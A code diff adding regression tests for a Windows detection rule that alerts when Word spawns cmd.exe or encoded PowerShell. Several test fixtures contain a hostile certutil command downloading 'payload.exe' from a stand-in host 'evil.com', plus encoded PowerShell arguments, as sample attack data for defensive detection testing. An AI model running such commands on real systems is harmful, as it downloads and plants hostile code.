@@ -1569,3 +1569,475 @@ def test_no_file_activity_no_t1204():
         "mitre_attack_technique" not in results[0].metadata
         or results[0].metadata["mitre_attack_technique"] != "T1204"
     )
+
+
+# ---------------------------------------------------------------------------
+# P5.2.2 regression tests: PowerShell executable matching
+# ---------------------------------------------------------------------------
+
+
+def test_powershell_exe_benign_no_alert() -> None:
+    """powershell.exe with ordinary command must not trigger encoded indicator."""
+    parent, child = _cmd_command(
+        event_id="evt-ps-01",
+        parent_name="WINWORD.EXE",
+        parent_pid=100,
+        pid=200,
+        ppid=100,
+        command_line="powershell.exe -Command Get-Process",
+    )
+    results = WindowsCommandShellRule().evaluate([parent, child])
+    assert results == []
+
+
+def test_pwsh_exe_benign_no_alert() -> None:
+    """pwsh.exe with ordinary command must not trigger encoded indicator."""
+    parent, child = _cmd_command(
+        event_id="evt-ps-02",
+        parent_name="WINWORD.EXE",
+        parent_pid=100,
+        pid=200,
+        ppid=100,
+        command_line="pwsh.exe -NoProfile -Command Get-Date",
+    )
+    results = WindowsCommandShellRule().evaluate([parent, child])
+    assert results == []
+
+
+def test_powershell_exe_encoded_triggers() -> None:
+    """powershell.exe with encoded command must trigger alert."""
+    parent, child = _cmd_command(
+        event_id="evt-ps-03",
+        parent_name="WINWORD.EXE",
+        parent_pid=100,
+        pid=200,
+        ppid=100,
+        command_line="powershell.exe -EncodedCommand SQBuAGwAbwBhAGQA",
+    )
+    results = WindowsCommandShellRule().evaluate([parent, child])
+    assert len(results) == 1
+    assert results[0].metadata["indicators"] == ["powershell_encoded"]
+
+
+def test_pwsh_exe_encoded_triggers() -> None:
+    """pwsh.exe with encoded command must trigger alert."""
+    parent, child = _cmd_command(
+        event_id="evt-ps-04",
+        parent_name="WINWORD.EXE",
+        parent_pid=100,
+        pid=200,
+        ppid=100,
+        command_line="pwsh.exe -enc AAAA",
+    )
+    results = WindowsCommandShellRule().evaluate([parent, child])
+    assert len(results) == 1
+    assert results[0].metadata["indicators"] == ["powershell_encoded"]
+
+
+def test_full_path_powershell_encoded_triggers() -> None:
+    """Full Windows path powershell.exe with encoded command triggers alert."""
+    parent, child = _cmd_command(
+        event_id="evt-ps-05",
+        parent_name="WINWORD.EXE",
+        parent_pid=100,
+        pid=200,
+        ppid=100,
+        command_line="C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -EncodedCommand SQBuAGwAbwBhAGQA",
+    )
+    results = WindowsCommandShellRule().evaluate([parent, child])
+    assert len(results) == 1
+    assert results[0].metadata["indicators"] == ["powershell_encoded"]
+
+
+def test_full_path_pwsh_encoded_triggers() -> None:
+    """Full Windows path pwsh.exe with encoded command triggers alert."""
+    parent, child = _cmd_command(
+        event_id="evt-ps-06",
+        parent_name="WINWORD.EXE",
+        parent_pid=100,
+        pid=200,
+        ppid=100,
+        command_line="C:\\Program Files\\PowerShell\\7\\pwsh.exe -enc AAAA",
+    )
+    results = WindowsCommandShellRule().evaluate([parent, child])
+    assert len(results) == 1
+    assert results[0].metadata["indicators"] == ["powershell_encoded"]
+
+
+def test_full_path_powershell_benign_no_alert() -> None:
+    """Full path powershell.exe with benign arguments does not trigger."""
+    parent, child = _cmd_command(
+        event_id="evt-ps-07",
+        parent_name="WINWORD.EXE",
+        parent_pid=100,
+        pid=200,
+        ppid=100,
+        command_line="C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -Command Get-Process",
+    )
+    results = WindowsCommandShellRule().evaluate([parent, child])
+    assert results == []
+
+
+def test_powershell_substring_boundary_no_alert() -> None:
+    """'powershell' as substring inside unrelated command must not trigger."""
+    parent, child = _cmd_command(
+        event_id="evt-ps-08",
+        parent_name="WINWORD.EXE",
+        parent_pid=100,
+        pid=200,
+        ppid=100,
+        command_line="notpowershell.exe -EncodedCommand SQBuAGwAbwBhAGQA",
+    )
+    results = WindowsCommandShellRule().evaluate([parent, child])
+    assert results == []
+
+
+# ---------------------------------------------------------------------------
+# P5.2.2 regression tests: Child detection restricted to process.create
+# ---------------------------------------------------------------------------
+
+
+def test_network_event_containing_cmd_exe_no_alert() -> None:
+    """A network.connection event containing cmd.exe must not generate alert."""
+    parent_raw = {
+        "event_id": "evt-net-parent",
+        "timestamp": "2024-01-01T00:00:00Z",
+        "event_type": "process.create",
+        "user": "user-1",
+        "host": "host-1",
+        "process": {
+            "name": "WINWORD.EXE",
+            "command_line": "WINWORD.EXE /safe",
+            "ppid": None,
+            "pid": 100,
+            "ProcessGuid": "{PARENT-GUID}",
+        },
+    }
+    parent_event = NormalizedEvent(
+        event_id=parent_raw["event_id"],
+        timestamp=parent_raw["timestamp"],
+        source="jsonl",
+        raw=parent_raw,
+        event_type="process.create",
+        user="user-1",
+        host="host-1",
+        process=ProcessInfo(
+            name=parent_raw["process"]["name"],
+            command_line=parent_raw["process"]["command_line"],
+            ppid=parent_raw["process"]["ppid"],
+            pid=parent_raw["process"]["pid"],
+            user="user-1",
+            process_guid=parent_raw["process"].get("ProcessGuid"),
+        ),
+    )
+    # Network event with cmd.exe in command_line - must NOT be evaluated as child
+    network_raw = {
+        "event_id": "evt-net-child",
+        "timestamp": "2024-01-01T00:00:01Z",
+        "event_type": "network.connection",
+        "user": "user-1",
+        "host": "host-1",
+        "process": {
+            "name": "cmd.exe",
+            "command_line": "cmd.exe /c certutil -urlcache -f http://evil.com/payload.exe C:\\payload.exe",
+            "ppid": 100,
+            "pid": 200,
+            "ProcessGuid": "{CHILD-GUID}",
+            "ParentProcessGuid": "{PARENT-GUID}",
+        },
+    }
+    network_event = NormalizedEvent(
+        event_id=network_raw["event_id"],
+        timestamp=network_raw["timestamp"],
+        source="jsonl",
+        raw=network_raw,
+        event_type="network.connection",
+        user="user-1",
+        host="host-1",
+        process=ProcessInfo(
+            name=network_raw["process"]["name"],
+            command_line=network_raw["process"]["command_line"],
+            ppid=network_raw["process"]["ppid"],
+            pid=network_raw["process"]["pid"],
+            user="user-1",
+            process_guid=network_raw["process"].get("ProcessGuid"),
+            parent_process_guid=network_raw["process"].get("ParentProcessGuid"),
+        ),
+    )
+    results = WindowsCommandShellRule().evaluate([parent_event, network_event])
+    assert results == []
+
+
+def test_file_event_containing_cmd_exe_no_alert() -> None:
+    """A file.create event containing cmd.exe must not generate alert."""
+    parent_raw = {
+        "event_id": "evt-file-parent",
+        "timestamp": "2024-01-01T00:00:00Z",
+        "event_type": "process.create",
+        "user": "user-1",
+        "host": "host-1",
+        "process": {
+            "name": "WINWORD.EXE",
+            "command_line": "WINWORD.EXE /safe",
+            "ppid": None,
+            "pid": 100,
+            "ProcessGuid": "{PARENT-GUID}",
+        },
+    }
+    parent_event = NormalizedEvent(
+        event_id=parent_raw["event_id"],
+        timestamp=parent_raw["timestamp"],
+        source="jsonl",
+        raw=parent_raw,
+        event_type="process.create",
+        user="user-1",
+        host="host-1",
+        process=ProcessInfo(
+            name=parent_raw["process"]["name"],
+            command_line=parent_raw["process"]["command_line"],
+            ppid=parent_raw["process"]["ppid"],
+            pid=parent_raw["process"]["pid"],
+            user="user-1",
+            process_guid=parent_raw["process"].get("ProcessGuid"),
+        ),
+    )
+    file_raw = {
+        "event_id": "evt-file-child",
+        "timestamp": "2024-01-01T00:00:01Z",
+        "event_type": "file.create",
+        "user": "user-1",
+        "host": "host-1",
+        "process": {
+            "name": "cmd.exe",
+            "command_line": "cmd.exe /c certutil -urlcache -f http://evil.com/payload.exe C:\\payload.exe",
+            "ppid": 100,
+            "pid": 200,
+            "ProcessGuid": "{CHILD-GUID}",
+            "ParentProcessGuid": "{PARENT-GUID}",
+        },
+    }
+    file_event = NormalizedEvent(
+        event_id=file_raw["event_id"],
+        timestamp=file_raw["timestamp"],
+        source="jsonl",
+        raw=file_raw,
+        event_type="file.create",
+        user="user-1",
+        host="host-1",
+        process=ProcessInfo(
+            name=file_raw["process"]["name"],
+            command_line=file_raw["process"]["command_line"],
+            ppid=file_raw["process"]["ppid"],
+            pid=file_raw["process"]["pid"],
+            user="user-1",
+            process_guid=file_raw["process"].get("ProcessGuid"),
+            parent_process_guid=file_raw["process"].get("ParentProcessGuid"),
+        ),
+    )
+    results = WindowsCommandShellRule().evaluate([parent_event, file_event])
+    assert results == []
+
+
+def test_dns_event_containing_cmd_exe_no_alert() -> None:
+    """A dns.query event containing cmd.exe must not generate alert."""
+    parent_raw = {
+        "event_id": "evt-dns-parent",
+        "timestamp": "2024-01-01T00:00:00Z",
+        "event_type": "process.create",
+        "user": "user-1",
+        "host": "host-1",
+        "process": {
+            "name": "WINWORD.EXE",
+            "command_line": "WINWORD.EXE /safe",
+            "ppid": None,
+            "pid": 100,
+            "ProcessGuid": "{PARENT-GUID}",
+        },
+    }
+    parent_event = NormalizedEvent(
+        event_id=parent_raw["event_id"],
+        timestamp=parent_raw["timestamp"],
+        source="jsonl",
+        raw=parent_raw,
+        event_type="process.create",
+        user="user-1",
+        host="host-1",
+        process=ProcessInfo(
+            name=parent_raw["process"]["name"],
+            command_line=parent_raw["process"]["command_line"],
+            ppid=parent_raw["process"]["ppid"],
+            pid=parent_raw["process"]["pid"],
+            user="user-1",
+            process_guid=parent_raw["process"].get("ProcessGuid"),
+        ),
+    )
+    dns_raw = {
+        "event_id": "evt-dns-child",
+        "timestamp": "2024-01-01T00:00:01Z",
+        "event_type": "dns.query",
+        "user": "user-1",
+        "host": "host-1",
+        "process": {
+            "name": "cmd.exe",
+            "command_line": "cmd.exe /c certutil -urlcache -f http://evil.com/payload.exe C:\\payload.exe",
+            "ppid": 100,
+            "pid": 200,
+            "ProcessGuid": "{CHILD-GUID}",
+            "ParentProcessGuid": "{PARENT-GUID}",
+        },
+    }
+    dns_event = NormalizedEvent(
+        event_id=dns_raw["event_id"],
+        timestamp=dns_raw["timestamp"],
+        source="jsonl",
+        raw=dns_raw,
+        event_type="dns.query",
+        user="user-1",
+        host="host-1",
+        process=ProcessInfo(
+            name=dns_raw["process"]["name"],
+            command_line=dns_raw["process"]["command_line"],
+            ppid=dns_raw["process"]["ppid"],
+            pid=dns_raw["process"]["pid"],
+            user="user-1",
+            process_guid=dns_raw["process"].get("ProcessGuid"),
+            parent_process_guid=dns_raw["process"].get("ParentProcessGuid"),
+        ),
+    )
+    results = WindowsCommandShellRule().evaluate([parent_event, dns_event])
+    assert results == []
+
+
+# ---------------------------------------------------------------------------
+# P5.2.2 regression tests: PID fallback timestamp validation
+# ---------------------------------------------------------------------------
+
+
+def test_pid_fallback_valid_timestamps_with_offset() -> None:
+    """Valid PID fallback with timezone-aware timestamps and parent before child
+    must produce an alert."""
+    parent_raw = {
+        "event_id": "evt-ts-off-parent",
+        "timestamp": "2024-01-01T00:00:00+00:00",
+        "event_type": "process.create",
+        "user": "user-1",
+        "host": "host-1",
+        "process": {
+            "name": "WINWORD.EXE",
+            "command_line": "WINWORD.EXE /safe",
+            "ppid": None,
+            "pid": 100,
+        },
+    }
+    child_raw = {
+        "event_id": "evt-ts-off-child",
+        "timestamp": "2024-01-01T00:00:01+00:00",
+        "event_type": "process.create",
+        "user": "user-1",
+        "host": "host-1",
+        "process": {
+            "name": "cmd.exe",
+            "command_line": "cmd.exe /c certutil -urlcache -f http://evil.com/payload.exe C:payload.exe",
+            "ppid": 100,
+            "pid": 200,
+        },
+    }
+    parent_event = NormalizedEvent(
+        event_id=parent_raw["event_id"],
+        timestamp=parent_raw["timestamp"],
+        source="jsonl",
+        raw=parent_raw,
+        event_type="process.create",
+        user="user-1",
+        host="host-1",
+        process=ProcessInfo(
+            name=parent_raw["process"]["name"],
+            command_line=parent_raw["process"]["command_line"],
+            ppid=parent_raw["process"]["ppid"],
+            pid=parent_raw["process"]["pid"],
+            user="user-1",
+        ),
+    )
+    child_event = NormalizedEvent(
+        event_id=child_raw["event_id"],
+        timestamp=child_raw["timestamp"],
+        source="jsonl",
+        raw=child_raw,
+        event_type="process.create",
+        user="user-1",
+        host="host-1",
+        process=ProcessInfo(
+            name=child_raw["process"]["name"],
+            command_line=child_raw["process"]["command_line"],
+            ppid=child_raw["process"]["ppid"],
+            pid=child_raw["process"]["pid"],
+            user="user-1",
+        ),
+    )
+    results = WindowsCommandShellRule().evaluate([parent_event, child_event])
+    assert len(results) == 1
+    assert results[0].metadata["parent_name"] == "winword"
+
+
+def test_pid_fallback_invalid_parent_timestamp_no_alert() -> None:
+    """Invalid parent timestamp -> PID fallback fails closed."""
+    parent_raw = {
+        "event_id": "evt-ts-invalid-parent",
+        "timestamp": "not-a-timestamp",
+        "event_type": "process.create",
+        "user": "user-1",
+        "host": "host-1",
+        "process": {
+            "name": "WINWORD.EXE",
+            "command_line": "WINWORD.EXE /safe",
+            "ppid": None,
+            "pid": 100,
+        },
+    }
+    child_raw = {
+        "event_id": "evt-ts-invalid-child",
+        "timestamp": "2024-01-01T00:00:01Z",
+        "event_type": "process.create",
+        "user": "user-1",
+        "host": "host-1",
+        "process": {
+            "name": "cmd.exe",
+            "command_line": "cmd.exe /c certutil -urlcache -f http://evil.com/payload.exe C:payload.exe",
+            "ppid": 100,
+            "pid": 200,
+        },
+    }
+    parent_event = NormalizedEvent(
+        event_id=parent_raw["event_id"],
+        timestamp=parent_raw["timestamp"],
+        source="jsonl",
+        raw=parent_raw,
+        event_type="process.create",
+        user="user-1",
+        host="host-1",
+        process=ProcessInfo(
+            name=parent_raw["process"]["name"],
+            command_line=parent_raw["process"]["command_line"],
+            ppid=parent_raw["process"]["ppid"],
+            pid=parent_raw["process"]["pid"],
+            user="user-1",
+        ),
+    )
+    child_event = NormalizedEvent(
+        event_id=child_raw["event_id"],
+        timestamp=child_raw["timestamp"],
+        source="jsonl",
+        raw=child_raw,
+        event_type="process.create",
+        user="user-1",
+        host="host-1",
+        process=ProcessInfo(
+            name=child_raw["process"]["name"],
+            command_line=child_raw["process"]["command_line"],
+            ppid=child_raw["process"]["ppid"],
+            pid=child_raw["process"]["pid"],
+            user="user-1",
+        ),
+    )
+    results = WindowsCommandShellRule().evaluate([parent_event, child_event])
+    assert results == []
